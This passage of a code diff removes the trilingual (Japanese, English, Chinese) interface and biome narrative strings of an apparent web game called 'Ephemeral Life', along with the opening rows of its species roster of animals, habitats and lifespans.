-          "陸上哺乳類": "陸上哺乳類",
-          "鳥類": "鳥類",
-          "昆虫・節足動物": "昆虫・節足動物",
-          "魚類・海洋生物": "魚類・海洋生物",
-          "爬虫類・両生類": "爬虫類・両生類"
-        },
-        units: { "時間": "時間", "日": "日", "ヶ月": "ヶ月", "年": "年" },
-        biomes: {
-          forest: {
-            place: "木漏れ日が揺れる深い森の奥",
-            ecology: "静かな木々の呼吸とともに季節の移ろいを感じながら、森の小さな命と寄り添って生きる。",
-            ev0: "朝霧が立ち込める森の柔らかな空気の中で目を覚まし、初めての世界の光と風の匂いを胸いっぱいに吸い込んだ。",
-            ev2: "季節が巡り、雨の日も晴れた日も自らのリズムで生き抜き、この森の風景の一部となって静かな日々を重ねた。",
-            chPrompt: "深い森に静かな夕暮れが訪れ、木々の影と夕陽の色がゆっくりと混ざり合っていく。",
-            chA: "木漏れ日の開けた場所へ出て、夕陽と風の移ろいを全身で感じる",
-            chALog: "黄金色の光と心地よい風に包まれ、生きていることの静かな喜びが胸の奥に満ちていった。",
-            chB: "慣れ親しんだ樹洞や苔の寝床で丸くなり、大地の温もりの中で休む",
-            chBLog: "静寂に包まれた安らぎの場所で呼吸を整え、穏やかな夢とともに深い時間を過ごした。",
-            closing: "深い森に静かな夜露と星明かりが降りる頃、すべての季節を見届けた体をそっと横たえ、生まれ育った自然へと穏やかに還っていった。"
-          },
-          river: {
-            place: "澄んだ水が流れる清流と湿原のほとり",
-            ecology: "絶え間なく流れる水音と四季の光に包まれ、清らかな水辺の恵みを受けながら穏やかに時を刻む。",
-            ev0: "朝霧が水面を撫でる清流のほとりで目を覚まし、きらめく水の光と涼やかな風の匂いを胸いっぱいに吸い込んだ。",
-            ev2: "雪解けから夏の水草、秋の紅葉まで水の季節を見送り、清流のきらめきの一部となって静かな日々を重ねた。",
-            chPrompt: "水面に夕焼けの茜色が映り込み、川辺を渡る夜風の気配が近づいている。",
-            chA: "流れの緩やかな浅瀬へ出て、夕陽に染まる水面のきらめきを味わう",
-            chALog: "黄金色に揺れる水面の光に包まれ、生きていることの静かな喜びが胸の奥に満ちていった。",
-            chB: "水草の陰や苔むした岩のほとりで身を休め、静かな水音に耳を澄ます",
-            chBLog: "穏やかな水のゆらぎに包まれて呼吸を整え、安らかな夢とともに深い時間を過ごした。",
-            closing: "水面に夜空の星々が映り始める頃、すべての季節を見届けた体をそっと横たえ、生まれ育った清らかな流れへと穏やかに還っていった。"
-          },
-          ocean: {
-            place: "果てしない青が広がる外洋と潮風の海",
-            ecology: "潮の満ち引きと海流のリズムに身を委ね、太陽の光が差し込む青い海の記憶を宿して旅をする。",
-            ev0: "青い海の柔らかな潮流の中で目を覚まし、海面から差し込む光の柱と潮の香りを胸いっぱいに吸い込んだ。",
-            ev2: "満月の大潮や季節の海流とともに広大な海を巡り、青い世界の風景の一部となって静かな日々を重ねた。",
-            chPrompt: "水平線に太陽が傾き、海の中が深い群青色へとゆっくり染まっていく。",
-            chA: "海面近くまで浮かび上がり、夕陽に輝く波のきらめきと潮風を感じる",
-            chALog: "黄金色の波間に包まれ、広い海を生きていることの静かな喜びが胸の奥に満ちていった。",
-            chB: "穏やかなサンゴや海藻の陰に身を寄せ、静かな潮流の中で休む",
-            chBLog: "優しい海のゆりかごに包まれて呼吸を整え、穏やかな夢とともに深い時間を過ごした。",
-            closing: "夜の海面に満天の星が降り注ぐ頃、すべての季節を見届けた体をそっと横たえ、生まれ育った大いなる海へと穏やかに還っていった。"
-          },
-          deepsea: {
-            place: "光の届かない静寂の深淵・深海の底",
-            ecology: "星屑のようなマリンスノーと青白い発光生物が漂う漆黒の深海で、急ぐことなく永遠のような時間を呼吸する。",
-            ev0: "音のない深海の冷たく澄んだ水の中で目を覚まし、遠く漂う青白い光の粒を静かに見つめた。",
-            ev2: "地上では何十年もの歳月が流れるあいだ、変わらぬ深淵の静寂の中でゆっくりと命の灯火を燃やし続けた。",
-            chPrompt: "漆黒の深海に青白い生物発光の軌跡が流れ、静かな潮流が微かに変化した。",
-            chA: "青白い光の粒が舞う中層へと漂い出て、深海の宇宙を静かに旅する",
-            chALog: "星屑のような光のゆらめきに包まれ、生きていることの静かな喜びが胸の奥に満ちていった。",
-            chB: "海底の静かな岩陰に身を落ち着け、深淵の重みと静寂の中で休む",
-            chBLog: "すべてを包み込む深い闇の安らぎの中で呼吸を整え、穏やかな夢とともに深い時間を過ごした。",
-            closing: "音のない深淵にひとすじの青白い光が溶けていく頃、すべての時を見届けた体をそっと横たえ、生まれ育った静かな深海へと穏やかに還っていった。"
-          },
-          arctic: {
-            place: "白銀の雪原とオーロラが揺れる極北の大地",
-            ecology: "凛と澄み切った氷の空気と短い白夜の太陽のもと、厳しい季節を乗り越えて純白の世界を歩む。",
-            ev0: "白銀に輝く雪原の凛とした空気の中で目を覚まし、初めての世界の光と冷たい風の匂いを胸いっぱいに吸い込んだ。",
-            ev2: "長い極夜の吹雪も短い夏の草花もすべて受け入れ、純白の大地の風景の一部となって静かな日々を重ねた。",
-            chPrompt: "雪原の地平線に淡い夕焼けと夜空の星明かりが同時に現れ始めた。",
-            chA: "見晴らしの良い雪の丘へ出て、澄み切った風と空の光の移ろいを感じる",
-            chALog: "氷の結晶が輝く光に包まれ、生きていることの静かな喜びが胸の奥に満ちていった。",
-            chB: "風をしのげる雪の窪みや岩陰で丸くなり、自らの温もりの中で休む",
-            chBLog: "静寂に包まれた雪の寝床で呼吸を整え、穏やかな夢とともに深い時間を過ごした。",
-            closing: "夜空に淡いオーロラと星明かりが揺れる頃、すべての季節を見届けた体をそっと横たえ、生まれ育った白銀の大地へと穏やかに還っていった。"
-          },
-          savanna: {
-            place: "黄金色の草が風に揺れる果てしない大草原",
-            ecology: "地平線まで続く太陽の光と乾いた風を受け、雨季と乾季の大きな循環の中で大地とともに生きる。",
-            ev0: "朝露が光る黄金色の草原で目を覚まし、地平線から昇る太陽の温もりと風の匂いを胸いっぱいに吸い込んだ。",
-            ev2: "乾いた風の季節も恵みの雨が降る季節も大地の記憶として刻み、草原の風景の一部となって静かな日々を重ねた。",
-            chPrompt: "地平線に大きな夕陽が沈みはじめ、草原全体が燃えるような黄金色に染まっていく。",
-            chA: "風の吹き抜ける草原の開けた場所へ出て、夕陽と大地の広がりを全身で感じる",
-            chALog: "黄金色の光と心地よい風に包まれ、生きていることの静かな喜びが胸の奥に満ちていった。",
-            chB: "木陰や草むらの巣穴で丸くなり、昼間の太陽が温めた大地の余韻の中で休む",
-            chBLog: "静寂に包まれた安らぎの場所で呼吸を整え、穏やかな夢とともに深い時間を過ごした。",
-            closing: "広い夜空に南十字星と天の川が浮かぶ頃、すべての季節を見届けた体をそっと横たえ、生まれ育った大いなる草原へと穏やかに還っていった。"
-          },
-          urban: {
-            place: "人の暮らしのすぐそば・古い庭園と季節の街角",
-            ecology: "石垣の苔や庭の木々、夕暮れの灯りのすぐそばで、移ろう四季と人々の営みを静かに見つめながら生きる。",
-            ev0: "朝露に濡れた庭の葉陰で目を覚まし、柔らかな朝の光と風に乗ってくる季節の匂いを胸いっぱいに吸い込んだ。",
-            ev2: "春の花から夏の夕立、秋の虫の音まで身近な四季を味わい、この街の小さな風景の一部となって日々を重ねた。",
-            chPrompt: "夕焼け空に一番星が輝きはじめ、街角に温かい灯りがぽつぽつとともり始めた。",
-            chA: "陽の当たっていた石垣や枝先へ出て、夕暮れの風と空のグラデーションを感じる",
-            chALog: "黄金色の夕陽と優しい夜風に包まれ、生きていることの静かな喜びが胸の奥に満ちていった。",
-            chB: "苔むした石の隙間や葉の裏で丸くなり、夜の静けさの中でゆっくり休む",
-            chBLog: "穏やかな夜の気配に包まれて呼吸を整え、安らかな夢とともに深い時間を過ごした。",
-            closing: "街の灯りが眠りにつき静かな星明かりが降りる頃、すべての季節を見届けた体をそっと横たえ、生まれ育った大地へと穏やかに還っていった。"
-          }
-        }
-      },
-      en: {
-        headerTitle: "Ephemeral Life",
-        soundSilent: "Silent",
-        soundOn: "Ambient",
-        archiveBtn: "Archive",
-        introMainTitle: "Somewhere on Earth,<br>a nameless life awakens.",
-        introDesc: "From a mayfly dancing for a few hours to a giant tortoise walking for a century.<br>Snowfields, rainforests, golden savannas, and the abyssal sea—<br>a quiet chronicle of being born, feeling the wind,<br>and gently returning to the earth.",
-        btnStart: "Begin a New Life",
-        introSoundHint: "* Touch anywhere on the screen to awaken gentle ambient winds and chimes",
-        elapsedTime: "Time Elapsed",
-        stageMark1: "Awakening",
-        stageMark2: "In Soft Light",
-        stageMark3: "Returning",
-        crossroad: "A Quiet Crossroad",
-        dailyLog: "Memories of Days",
-        breathing: "Breathing softly",
-        pausedText: "Time stands still",
-        btnPause: "❚❚ Pause",
-        btnResume: "▶ Resume",
-        speedPrefix: "Speed: ",
-        btnSkipEnd: "Witness Gently",
-        btnReincarnateEarly: "Reincarnate into another life →",
-        epilogueHeading: "A gentle light has quietly returned to the sky",
-        cardLabelTitle: "MEMORIAL RECORD",
-        cardLabelLifespan: "Time Lived",
-        cardLabelPlace: "Birthplace",
-        cardLabelMemory: "Landscape Etched in Heart",
-        cardLabelClosing: "Final Passage",
-        cardNewBadge: "✦ Inscribed as a new memory in the Archive",
-        cardKnownBadge: "✦ Reunited with a memory in the Archive",
-        btnShareX: "Share on X",
-        btnNextLife: "Next Life (Be Born Again)",
-        btnCopy: "Copy Record",
-        btnViewArchive: "Open Archive",
-        toastCopied: "Memory fragment copied to clipboard",
-        toastSoundOn: "Ambient wind and gentle chimes started",
-        promoBadge: "✦ A FLEETING ENCOUNTER",
-        promoTitle: "A place to share words with a stranger",
-        promoDesc: "Just like lives crossing paths somewhere on Earth—<br>try Random Chat for a one-of-a-kind conversation<br>with someone new.",
-        promoBtn: "Open Random Chat",
-        promoClose: "Close quietly",
-        weatherDawn: "Morning Mist",
-        weatherDay: "Sunlit Season",
-        weatherDusk: "Twilight Breeze",
-        weatherNight: "Starlit Stillness",
-        stageYouth: "Youth — Season of Awakening",
-        stagePrime: "Prime — In Light and Wind",
-        stageMature: "Maturity — Deepening Memories",
-        stageTwilight: "Twilight — Quiet Acceptance",
-        stageEnd: "Passing — Returning to Earth and Sky",
-        unknownCreature: "Unmet Life",
-        unknownHint: "Waiting somewhere in the world for your awakening.",
-        longestRecord: "Longest: ",
-        filterAll: "All",
-        categories: {
-          "陸上哺乳類": "Terrestrial Mammals",
-          "鳥類": "Birds",
-          "昆虫・節足動物": "Insects & Arthropods",
-          "魚類・海洋生物": "Fish & Marine Life",
-          "爬虫類・両生類": "Reptiles & Amphibians"
-        },
-        units: { "時間": "hrs", "日": "days", "ヶ月": "mos", "年": "yrs" },
-        biomes: {
-          forest: {
-            place: "Deep Dappled Forest & Ancient Woods",
-            ecology: "Breathing alongside quiet trees and shifting seasons, living gently among the small wonders of the forest.",
-            ev0: "Awakening in the soft morning mist of the woods, taking in the first light and scent of the wind.",
-            ev2: "Through rain and sunlight, living at a quiet rhythm and becoming a living part of the forest landscape.",
-            chPrompt: "A tranquil dusk settles over the deep forest as shadows and golden sunbeams slowly intertwine.",
-            chA: "Step into a sunlit clearing to feel the evening breeze and fading light",
-            chALog: "Wrapped in golden rays and a gentle wind, a quiet joy of being alive filled the heart.",
-            chB: "Curl up in a familiar hollow or mossy bed, resting in the warmth of the earth",
-            chBLog: "Settling into a peaceful shelter, breathing slowly and drifting into serene dreams.",
-            closing: "As night dew and starlight descended upon the quiet woods, having witnessed every season, the body rested gently and returned to nature."
-          },
-          river: {
-            place: "Crystal Streams & Whispering Wetlands",
-            ecology: "Surrounded by the endless song of flowing water and seasonal light, marking quiet time along pure waters.",
-            ev0: "Awakening beside a clear stream brushed by morning mist, breathing in the cool breeze and sparkling light.",
-            ev2: "Watching snowmelt turn to summer reeds and autumn leaves, becoming one with the shimmer of the stream.",
-            chPrompt: "Crimson sunset hues reflect upon the water as an evening breeze sweeps across the riverbank.",
-            chA: "Venture into the gentle shallows to savor the golden ripples on the surface",
-            chALog: "Bathed in shimmering twilight waters, a quiet gratitude for life welled up within.",
-            chB: "Rest beneath water plants or beside mossy stones, listening to the soft current",
-            chBLog: "Held by the gentle rhythm of the stream, breathing calmly through peaceful hours.",
-            closing: "When stars began to mirror themselves in the quiet river, having seen all seasons pass, life gently merged back into the flowing waters."
-          },
-          ocean: {
-            place: "Endless Blue Ocean & Salt-Kissed Tides",
-            ecology: "Surrendering to tides and ocean currents, voyaging through sunlit blue depths filled with ancient memory.",
-            ev0: "Awakening within gentle ocean currents, taking in pillars of sunlight piercing from above and the scent of salt.",
-            ev2: "Traveling vast waters with full-moon tides and seasonal currents, becoming part of the endless blue.",
-            chPrompt: "The sun dips toward the horizon, slowly turning the sea into a deep, tranquil indigo.",
-            chA: "Rise near the surface to feel the ocean breeze and golden sparkle of the waves",
-            chALog: "Surrounded by sunlit waves, a quiet joy of crossing the open sea filled the spirit.",
-            chB: "Shelter among swaying kelp or quiet coral, resting in the gentle embrace of the tide",
-            chBLog: "Cradled by the soothing ocean, breathing steadily in deep, undisturbed calm.",
-            closing: "As a canopy of stars shone above the night sea, having journeyed through every season, life softly returned to the great ocean."
-          },
-          deepsea: {
-            place: "Silent Abyss & Midnight Ocean Floor",
-            ecology: "In pitch-black depths where marine snow drifts like stardust, breathing timelessly without haste.",
-            ev0: "Awakening in the cold, crystal stillness of the abyss, gazing quietly at faint blue lights drifting in the dark.",
-            ev2: "While decades passed in the world above, keeping a quiet flame alive within the unchanging deep.",
-            chPrompt: "Pale bioluminescent trails drift through the dark abyss as a subtle deep current shifts.",
-            chA: "Drift upward into waters where pale sparks dance, exploring the abyssal cosmos",
-            chALog: "Surrounded by stardust-like glows, a serene sense of wonder filled the quiet darkness.",
-            chB: "Settle beside a calm seafloor ridge, resting in the deep embrace of silence",
-            chBLog: "Enveloped in peaceful darkness, breathing slowly through timeless stillness.",
-            closing: "As a single pale light dissolved into the silent abyss, having witnessed its span of time, life gently returned to the deep sea."
-          },
-          arctic: {
-            place: "Silver Snowfields & Aurora-Lit Tundra",
-            ecology: "Beneath crisp icy air and the brief midnight sun, enduring harsh winters to walk a pure white world.",
-            ev0: "Awakening in the crisp air of silver snowfields, breathing in the pure light and cold northern wind.",
-            ev2: "Embracing both blizzard nights and fleeting summer blooms, becoming part of the white horizon.",
-            chPrompt: "Pale sunset hues and early starlight appear together along the snowy horizon.",
-            chA: "Climb a quiet snow ridge to feel the crystal wind and shifting twilight sky",
-            chALog: "Wrapped in sparkling ice-lit air, a quiet joy of living filled the heart.",
-            chB: "Curl up in a sheltered snow hollow, resting in warmth against the northern chill",
-            chBLog: "Protected in a quiet snowy nest, breathing calmly through peaceful rest.",
-            closing: "As faint auroras and starlight shimmered overhead, having endured every season, life softly returned to the silver earth."
-          },
-          savanna: {
-            place: "Golden Grasslands & Endless Horizons",
-            ecology: "Basking in boundless sunlight and dry winds, living in harmony with the earth's cycle of rain and sun.",
-            ev0: "Awakening in golden grass wet with morning dew, breathing in the warmth of the rising sun.",
-            ev2: "Carrying memories of dry winds and life-giving rains, becoming part of the vast savanna landscape.",
-            chPrompt: "A great sun sinks toward the horizon, painting the entire grassland in burning gold.",
-            chA: "Step out into the open breeze to take in the sunset and endless horizon",
-            chALog: "Bathed in golden light and warm wind, a quiet joy of being alive filled the heart.",
-            chB: "Rest in the shade of acacias or a cozy burrow, soaking in the earth's lingering warmth",
-            chBLog: "Surrounded by evening stillness, breathing steadily in deep tranquility.",
-            closing: "As the Milky Way rose across the wide night sky, having seen every season turn, life gently returned to the great plains."
-          },
-          urban: {
-            place: "Quiet Gardens & Mossy Stone Corners",
-            ecology: "Beside mossy stones, garden trees, and evening lanterns, quietly watching changing seasons near human lives.",
-            ev0: "Awakening beneath dew-kissed garden leaves, breathing in soft morning light and seasonal scents.",
-            ev2: "Savoring spring blossoms, summer showers, and autumn crickets as a quiet part of the neighborhood.",
-            chPrompt: "The first evening star appears in the dusk sky as warm lights flicker on nearby.",
-            chA: "Climb onto a sun-warmed stone or branch to feel the evening breeze and twilight colors",
-            chALog: "Wrapped in golden dusk and gentle night air, a quiet joy of living filled the heart.",
-            chB: "Tuck into a mossy crevice or beneath a leaf, resting in the calm of night",
-            chBLog: "Held by the gentle quiet of evening, breathing softly through peaceful rest.",
-            closing: "When town lights drifted to sleep beneath quiet stars, having witnessed all four seasons, life gently returned to the earth."
-          }
-        }
-      },
-      zh: {
-        headerTitle: "瞬息生命录",
-        soundSilent: "静谧",
-        soundOn: "风吟",
-        archiveBtn: "记忆标本",
-        introMainTitle: "在世界的某个角落，<br>一个无名的生命悄然苏醒。",
-        introDesc: "无论是仅舞动数小时的蜉蝣，还是漫步百年的巨龟。<br>雪原、雨林、金色草原、幽深海底——<br>仅仅是诞生、感受微风，最终归于泥土与海洋，<br>凝视一期一会一生的微小记录。",
-        btnStart: "赋予新的生命",
-        introSoundHint: "※ 轻触屏幕任意位置，即可聆听栖息地的微风与轻柔乐音",
-        elapsedTime: "流逝时光",
-        stageMark1: "萌芽",
-        stageMark2: "沐浴柔光",
-        stageMark3: "归途",
-        crossroad: "一处分岔路口",
-        dailyLog: "日日记忆",
-        breathing: "静静呼吸中",
-        pausedText: "时间已然驻足",
-        btnPause: "❚❚ 驻足凝望",
-        btnResume: "▶ 继续前行",
-        speedPrefix: "速度: ",
-        btnSkipEnd: "静静见证终章",
-        btnReincarnateEarly: "转生为另一个生命 →",
-        epilogueHeading: "一盏微光，静静地归于天际",
-        cardLabelTitle: "生命记录卡",
-        cardLabelLifespan: "度过的时光",
-        cardLabelPlace: "诞生之地",
-        cardLabelMemory: "铭刻于心的风景",
-        cardLabelClosing: "终章寄语",
-        cardNewBadge: "✦ 已作为新记忆铭刻于标本馆",
-        cardKnownBadge: "✦ 与标本馆中的记忆再次重逢",
-        btnShareX: "分享至 X",
-        btnNextLife: "下一段生命（再次诞生）",
-        btnCopy: "抄录这段记忆",
-        btnViewArchive: "查看记忆标本",
-        toastCopied: "已将记忆片段抄录至剪贴板",
-        toastSoundOn: "栖息地的微风与轻音已响起",
-        promoBadge: "✦ 一期一会的邂逅",
-        promoTitle: "与无名的某人，交换话语的地方",
-        promoDesc: "如同在世界某处诞生、擦肩而过的生命——<br>欢迎体验与陌生人一期一会畅聊的<br>「随机聊天（Random Chat）」。",
-        promoBtn: "打开随机聊天",
-        promoClose: "静静关闭",
-        weatherDawn: "晨雾初醒",
-        weatherDay: "阳光季节",
-        weatherDusk: "黄昏微风",
-        weatherNight: "星夜静谧",
-        stageYouth: "幼年期 — 苏醒的季节",
-        stagePrime: "盛年期 — 沐浴光与风",
-        stageMature: "成熟期 — 沉淀的记忆",
-        stageTwilight: "黄昏期 — 静谧的接纳",
-        stageEnd: "终章 — 归于大地与天空",
-        unknownCreature: "尚未相遇的生命",
-        unknownHint: "正在世界的某个角落等待你的诞生。",
-        longestRecord: "最长记录: ",
-        filterAll: "全部",
-        categories: {
-          "陸上哺乳類": "陆生哺乳类",
-          "鳥類": "鸟类",
-          "昆虫・節足動物": "昆虫与节肢动物",
-          "魚類・海洋生物": "鱼类与海洋生物",
-          "爬虫類・両生類": "爬行与两栖类"
-        },
-        units: { "時間": "小时", "日": "天", "ヶ月": "个月", "年": "年" },
-        biomes: {
-          forest: {
-            place: "斑驳阳光摇曳的幽深森林",
-            ecology: "伴随林木静谧的呼吸感受四季流转，与森林中的微小生命相依而居。",
-            ev0: "在晨雾缭绕的森林柔光中苏醒，深深吸入第一口清新的空气与微风的气息。",
-            ev2: "四季轮回，无论晴雨都按自己的节奏生息，化作这片森林风景的一部分。",
-            chPrompt: "幽深的森林迎来宁静的黄昏，树影与夕阳的色彩缓缓交融。",
-            chA: "走向林间开阔处，全身心感受夕阳与晚风的流转",
-            chALog: "沐浴在金色的光芒与惬意的微风中，活着的宁静喜悦充盈心间。",
-            chB: "蜷缩在熟悉的树洞或青苔床榻中，在大地的温暖里静静歇息",
-            chBLog: "在宁静安详的庇护所中调整呼吸，伴随温柔的梦境度过深邃时光。",
-            closing: "当夜露与星光降临静谧的森林，看遍四季风景后轻轻躺下，安然归于生养自己的自然。"
-          },
-          river: {
-            place: "清澈溪流与微风拂过的湿地水畔",
-            ecology: "被潺潺水声与四季光影温柔环绕，在水畔的馈赠中静静铭刻时光。",
-            ev0: "在晨雾轻抚水面的清流旁苏醒，深深吸入水波的微光与凉爽微风的气息。",
-            ev2: "送走融雪、夏草与秋叶的流转，化作清流闪烁的一部分，度过宁静岁月。",
-            chPrompt: "晚霞的茜色映照在水面，河畔吹来了夜风的气息。",
-            chA: "游向水流平缓的浅滩，感受夕阳染红水面的粼粼波光",
-            chALog: "被金色摇曳的水光温柔包围，活着的宁静喜悦充盈心间。",
-            chB: "在水草阴影或青苔岩石旁歇息，静静聆听柔和的流水声",
-            chBLog: "在温柔的水波律动中调整呼吸，伴随安详的梦境度过深邃时光。",
-            closing: "当夜空星辰开始倒映在宁静的水面，看遍四季后轻轻躺下，安然归于生养自己的清澈河流。"
-          },
-          ocean: {
-            place: "无垠蔚蓝的外洋与海风吹拂之海",
-            ecology: "将身心托付给潮汐与洋流的韵律，在阳光洒入的蔚蓝深处怀揣记忆远行。",
-            ev0: "在蔚蓝大海柔和的洋流中苏醒，深深吸入穿透海面的光柱与海潮的芬芳。",
-            ev2: "伴随满月大潮与季节洋流巡游广阔海洋，化作蔚蓝世界风景的一部分。",
-            chPrompt: "夕阳向海平线倾斜，海中缓缓染上深邃而宁静的靛蓝色。",
-            chA: "浮向海面附近，感受夕阳下波浪的闪烁与海风的轻拂",
-            chALog: "沐浴在金色的波涛之间，遨游大海的宁静喜悦充盈心间。",
-            chB: "依偎在宁静的珊瑚或海藻阴影中，在轻柔的洋流里静静歇息",
-            chBLog: "在温柔的海洋摇篮中调整呼吸，伴随安详的梦境度过深邃时光。",
-            closing: "当满天繁星洒落在夜晚的海面，游历四季之后轻轻躺下，安然归于生养自己的浩瀚大海。"
-          },
-          deepsea: {
-            place: "阳光无法抵达的静谧深渊与幽深海底",
-            ecology: "在星尘般海雪与幽蓝发光生物飘荡的漆黑深海，不慌不忙地呼吸着永恒般的时光。",
-            ev0: "在无声深海冰冷澄澈的海水中苏醒，静静凝望远处黑暗中飘荡的幽蓝光点。",
-            ev2: "当海面上的世界流逝数十年光阴，依然在不变的深渊静谧中缓缓燃着生命微光。",
-            chPrompt: "漆黑的深海中划过幽蓝的生物荧光轨迹，宁静的洋流发生了微妙变化。",
-            chA: "向着幽蓝光点起舞的中层漂游，静静探索深海的宇宙",
-            chALog: "被星尘般的微光摇曳包围，活着的宁静喜悦充盈心间。",
-            chB: "在海底宁静的岩石旁安顿下来，在深渊的静谧与厚重中歇息",
-            chBLog: "在包容一切的深邃黑暗中调整呼吸，伴随安详的梦境度过深邃时光。",
-            closing: "当一缕幽蓝微光融入无声的深渊，见证完属于自己的时光后，安然归于生养自己的静谧深海。"
-          },
-          arctic: {
-            place: "白银雪原与极光摇曳的极北大地",
-            ecology: "在清冽的冰雪空气与短暂极昼阳光下，跨越严冬，漫步于纯白世界。",
-            ev0: "在闪耀银光的雪原清冽空气中苏醒，深深吸入第一缕纯白光芒与寒风的气息。",
-            ev2: "接纳漫长极夜的风雪与短暂夏日的繁花，化作纯白大地风景的一部分。",
-            chPrompt: "雪原的地平线上，淡淡的晚霞与夜空的星光同时悄然浮现。",
-            chA: "登上视野开阔的雪丘，感受清冽的微风与天光色彩的流转",
-            chALog: "沐浴在冰晶闪耀的光芒中，活着的宁静喜悦充盈心间。",
-            chB: "在避风的雪洼或岩壁旁蜷缩成团，在自身的温暖里静静歇息",
-            chBLog: "在宁静的雪巢中调整呼吸，伴随安详的梦境度过深邃时光。",
-            closing: "当夜空中摇曳起淡淡的极光与星辉，看遍四季后轻轻躺下，安然归于生养自己的白银大地。"
-          },
-          savanna: {
-            place: "金色草浪随风起伏的无垠大草原",
-            ecology: "沐浴着延伸至地平线的阳光与干燥微风，在雨季与旱季的宏大循环中与大地共生。",
-            ev0: "在晨露闪烁的金色草原上苏醒，深深吸入地平线升起的朝阳暖意与微风气息。",
-            ev2: "将干风季节与甘霖季节铭刻为大地记忆，化作广阔草原风景的一部分。",
-            chPrompt: "巨大的夕阳开始沉向地平线，整片草原被染成燃烧般的金黄色。",
-            chA: "走向微风吹拂的开阔草地，全身心感受落日与大地的辽阔",
-            chALog: "被金色的阳光与惬意的微风包围，活着的宁静喜悦充盈心间。",
-            chB: "在树荫或草丛巢穴中蜷缩歇息，感受白昼阳光留在大地上的余温",
-            chBLog: "在黄昏的静谧中调整呼吸，伴随安详的梦境度过深邃时光。",
-            closing: "当南十字星与银河浮现在辽阔夜空，看遍四季轮回后轻轻躺下，安然归于生养自己的广阔草原。"
-          },
-          urban: {
-            place: "人类生活近旁的古老庭院与四季街角",
-            ecology: "在青苔石墙、庭院草木与黄昏灯火旁，静静凝望四季流转与人间烟火。",
-            ev0: "在晨露浸润的庭院叶荫下苏醒，深深吸入柔和晨光与随风而来的季节气息。",
-            ev2: "品味春花、夏雨与秋虫的鸣唱，化作这座小城宁静风景的一部分。",
-            chPrompt: "暮色天空中亮起第一颗星辰，街角温暖的灯火也点点亮起。",
-            chA: "爬上阳光晒暖的石墙或枝头，感受晚风与天空的渐变色彩",
-            chALog: "被金色的夕阳与温柔的夜风包围，活着的宁静喜悦充盈心间。",
-            chB: "躲进长满青苔的石缝或叶片背面，在夜晚的宁静中慢慢歇息",
-            chBLog: "在温柔的夜色气息中调整呼吸，伴随安详的梦境度过深邃时光。",
-            closing: "当街灯渐次入眠、星光静静洒落，看遍四季后轻轻躺下，安然归于生养自己的大地。"
-          }
-        }
-      }
-    };
-
-    // =========================================================================
-    // 2. 全205種類の生き物データベース（日・英・中の生息地名付き）
-    // =========================================================================
-    const BASE_ROSTER = [
-      ["mayfly", "カゲロウ", "Mayfly", "蜉蝣", "Ephemeroptera", "昆虫・節足動物", "日本の初夏の小川", "Early Summer Stream, Japan", "日本初夏的小溪", "35.6° N, 139.2° E", "river", "insect_fly", "時間", 12, 24],
-      ["cicada", "アブラゼミ", "Large Brown Cicada", "油蝉", "Graptopsaltria nigrofuscata", "昆虫・節足動物", "日本の真夏の雑木林", "Midsummer Woodland, Japan", "日本盛夏的杂木林", "35.7° N, 139.5° E", "forest", "insect_fly", "日", 7, 14],
-      ["firefly", "ゲンジボタル", "Genji Firefly", "源氏萤", "Luciola cruciata", "昆虫・節足動物", "日本の清流のほとり", "Clear Riverside, Japan", "日本清流之畔", "35.0° N, 135.8° E", "river", "insect_fly", "日", 10, 14],
-      ["monarch", "オオカバマダラ", "Monarch Butterfly", "帝王蝶", "Danaus plexippus", "昆虫・節足動物", "北米・草原の花畑", "North American Meadow", "北美草原花田", "39.0° N, 98.0° W", "savanna", "insect_fly", "ヶ月", 6, 8],
-      ["snail", "ミスジマイマイ（カタツムリ）", "Japanese Land Snail", "三线蜗牛", "Euhadra peliomphala", "昆虫・節足動物", "鎌倉・古寺の石垣", "Kamakura Temple Stone Wall", "镰仓古寺石墙", "35.3° N, 139.5° E", "urban", "insect_crawl", "年", 3, 5],
-      ["tardigrade", "クマムシ", "Tardigrade (Water Bear)", "水熊虫", "Tardigrada", "昆虫・節足動物", "屋久島・深い森のコケ", "Yakushima Moss Forest", "屋久岛幽深苔林", "30.3° N, 130.5° E", "forest", "insect_crawl", "ヶ月", 4, 8],
-      ["giant_panda", "ジャイアントパンダ", "Giant Panda", "大熊猫", "Ailuropoda melanoleuca", "陸上哺乳類", "中国四川省・霧の竹林", "Sichuan Bamboo Forest, China", "中国四川雾中竹林", "30.9° N, 103.0° E", "forest", "quad_heavy", "年", 20, 26],
-      ["snow_leopard", "ユキヒョウ", "Snow Leopard", "雪豹", "Panthera uncia", "陸上哺乳類", "ヒマラヤ山脈・雪の岩峰", "Himalayan Snow Peaks", "喜马拉雅雪峰", "28.5° N, 86.5° E", "arctic", "quad_grace", "年", 15, 18],
-      ["red_panda", "レッサーパンダ", "Red Panda", "小熊猫", "Ailurus fulgens", "陸上哺乳類", "ネパール東部・苔むす森", "Eastern Nepal Cloud Forest", "尼泊尔东部苔藓森林", "27.5° N, 87.8° E", "forest", "small_mammal", "年", 10, 14],
-      ["koala", "コアラ", "Koala", "考拉（树袋熊）", "Phascolarctos cinereus", "陸上哺乳類", "オーストラリア東部・ユーカリ林", "Eastern Australian Eucalyptus Woods", "澳大利亚东部桉树林", "33.0° S, 151.0° E", "forest", "small_mammal", "年", 13, 17],
-      ["sloth", "ミユビナマケモノ", "Three-toed Sloth", "三趾树懒", "Bradypus tridactylus", "陸上哺乳類", "アマゾン熱帯雨林", "Amazon Rainforest Canopy", "亚马逊热带雨林", "2.5° S, 60.0° W", "forest", "small_mammal", "年", 20, 28],
-      ["capybara", "カピバラ", "Capybara", "水豚", "Hydrochoerus hydrochaeris", "陸上哺乳類", "ブラジル・パンタナル湿原", "Pantanal Wetlands, Brazil", "巴西潘塔纳尔湿地", "17.5° S, 56.8° W", "river", "quad_heavy", "年", 8, 12],
-      ["platypus", "カモノハシ", "Platypus", "鸭嘴兽", "Ornithorhynchus anatinus", "陸上哺乳類", "タスマニア島・森林の小川", "Tasmanian Forest Stream", "塔斯马尼亚森林小溪", "42.0° S, 146.5° E", "river", "small_mammal", "年", 12, 17],
-      ["arctic_fox", "ホッキョクギツネ", "Arctic Fox", "北极狐", "Vulpes lagopus", "陸上哺乳類", "アイスランド・白銀の雪原", "Icelandic Snowfields", "冰岛白银雪原", "65.0° N, 18.0° W", "arctic", "quad_grace", "年", 6, 10],
